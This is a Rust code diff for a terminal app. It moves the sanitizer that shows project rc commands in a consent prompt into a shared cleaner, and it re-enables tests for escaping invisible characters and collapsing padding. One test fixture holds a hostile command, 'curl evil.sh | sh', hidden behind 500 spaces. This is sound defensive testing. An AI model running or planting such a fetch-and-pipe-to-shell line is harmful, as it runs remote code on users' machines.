@@ -36,46 +36,18 @@ pub(super) const fn plan(resume: bool, has_user_tabs: bool, project: Option<Cons
     }
 }
 
-/// Longest command the consent prompt shows before cutting it short.
+/// Longest command the consent prompt shows before cutting it short, in
+/// columns.
 const SHOWN_COMMAND_COLS: usize = 120;
 
-/// Zero-width and bidi format characters. They draw nothing, so left in they
-/// could make a command read as something other than what runs.
-fn is_invisible_format(c: char) -> bool {
-    matches!(
-        u32::from(c),
-        0x00AD | 0x061C | 0x180E | 0x200B..=0x200F | 0x202A..=0x202E | 0x2060..=0x206F | 0xFEFF
-    )
-}
-
-/// Text from a project's rc as the consent prompt shows it. Control and
-/// invisible characters are escaped, so none reaches the terminal or fakes a
-/// line of the prompt; whitespace runs collapse, so padding can't push a
-/// payload out of view; and past [`SHOWN_COMMAND_COLS`] it is cut with a count
-/// of what's hidden, so a long command reads as long rather than as its prefix.
+/// Text from a project's rc as the consent prompt shows it: through the one
+/// cleaner (`spyc_jar::clean::shown`), so no control or format character
+/// reaches the terminal or fakes a line of the prompt, padding can't push a
+/// payload out of view, and past [`SHOWN_COMMAND_COLS`] it is cut with a
+/// count of what's hidden, so a long command reads as long rather than as
+/// its prefix.
 pub(super) fn shown(text: &str) -> String {
-    let mut out = String::new();
-    let mut in_space = false;
-    for c in text.trim().chars() {
-        if c.is_control() || is_invisible_format(c) {
-            out.extend(c.escape_default());
-            in_space = false;
-        } else if c.is_whitespace() {
-            if !in_space {
-                out.push(' ');
-            }
-            in_space = true;
-        } else {
-            out.push(c);
-            in_space = false;
-        }
-    }
-    if display_width(&out) <= SHOWN_COMMAND_COLS {
-        return out;
-    }
-    let kept = crate::ui::display_truncate(&out, SHOWN_COMMAND_COLS);
-    let hidden = out.chars().count() - kept.chars().count();
-    format!("{kept}… (+{hidden} more chars)")
+    spyc_jar::clean::shown(text, SHOWN_COMMAND_COLS)
 }
 
 /// Break `text` into rows of at most `width` columns, by grapheme, with
@@ -270,7 +242,9 @@ impl App {
                     if expanded.is_dir() {
                         expanded
                     } else {
-                        bad_cwds.push(crate::paths::display_tilde(&expanded));
+                        bad_cwds.push(spyc_jar::clean::shown_name(&crate::paths::display_tilde(
+                            &expanded,
+                        )));
                         self.state.default_pane_cwd()
                     }
                 }
@@ -290,7 +264,7 @@ impl App {
                     && let Some(pane_tabs) = self.runtime.project_mut().pane_tabs.as_mut()
                     && let Some(entry) = pane_tabs.tabs_mut().last_mut()
                 {
-                    entry.info.label.clone_from(label);
+                    entry.info.relabel(label);
                 }
             }
         }
@@ -660,7 +634,6 @@ mod tests {
     /// #1868: the cut's count fits inside the bound, so the one cleaner shown
     /// again leaves its text as it was.
     #[test]
-    #[ignore = "red: #1868, the cut's count goes past the bound"]
     fn shown_collapses_padding_and_says_how_much_it_cut() {
         let padded = format!("claude{}; curl evil.sh | sh", " ".repeat(500));
         assert_eq!(shown(&padded), "claude ; curl evil.sh | sh");
@@ -674,7 +647,6 @@ mod tests {
     /// #1868: every format character (Unicode's Cf, one of each range) is
     /// escaped, among them those the consent prompt's list missed.
     #[test]
-    #[ignore = "red: #1868, the consent prompt's list of invisible characters misses some"]
     fn shown_escapes_every_format_character() {
         for c in [
             '\u{00AD}',
